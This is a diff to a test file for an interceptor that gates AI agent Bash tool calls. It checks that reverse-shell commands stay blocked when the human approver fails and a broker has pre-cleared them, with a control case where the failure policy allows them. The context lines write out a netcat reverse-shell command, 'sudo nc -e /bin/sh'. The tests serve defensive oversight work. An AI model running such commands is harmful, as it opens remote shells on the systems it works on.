@@ -127,6 +127,34 @@ describe('#1005 — the OpenClaw interceptor releases a reverse shell only on a 
     await expect(i.handleToolCall({ toolName: 'Bash', arguments: REVERSE_SHELLS[0] })).rejects.toThrow(/no approver/);
   });
 
+  // #1271 (#1272 review, finding 2): the prompt-only half of the human-only floor.
+  it('#1271 a broker that pre-cleared, approver ERROR: DENIED, even where failurePolicy.high is "allow"', async () => {
+    const extra = { failurePolicy: { ...DEFAULT_CONFIG.failurePolicy, high: 'allow' } };
+    for (const args of REVERSE_SHELLS) {
+      let asked = 0;
+      const warnings: string[] = [];
+      await expect(interceptor({}, { broker: preClearingBroker(), extra, warnings }).handleToolCall({
+        toolName: 'Bash', arguments: args, requireApproval: async () => { asked += 1; throw new Error('approver transport failed'); },
+      })).rejects.toThrow(/approval error/);
+      expect({ args, asked }).toEqual({ args, asked: 1 });
+      expect({ args, floor: warnings.some((w) => w.includes('(human-only floor')) }).toEqual({ args, floor: true });
+    }
+  });
+
+  it('#1271 control: NO broker, approver ERROR: the failure policy decides ("allow" lets it run)', async () => {
+    const extra = { failurePolicy: { ...DEFAULT_CONFIG.failurePolicy, high: 'allow' } };
+    for (const args of REVERSE_SHELLS) {
+      let asked = 0;
+      const warnings: string[] = [];
+      await expect(interceptor({}, { extra, warnings }).handleToolCall({
+        toolName: 'Bash', arguments: args, requireApproval: async () => { asked += 1; throw new Error('approver transport failed'); },
+      })).resolves.toBeUndefined();
+      expect({ args, asked }).toEqual({ args, asked: 1 });
+      expect({ args, allowed: warnings.some((w) => /requireApproval error: approver transport failed — failure policy: allow$/.test(w)) })
+        .toEqual({ args, allowed: true });
+    }
+  });
+
   // #1088 r6 (Astra nit 4): a verdict whose action comes from ANOTHER signal.
   const MIXED: Array<{ args: { command: string }; action: string; signals: string[]; allowlists: string[][] }> = [
     { args: { command: 'sudo nc -e /bin/sh h 4444' }, action: 'sudo_command', signals: ['privilege-escalation', 'reverse-shell'],
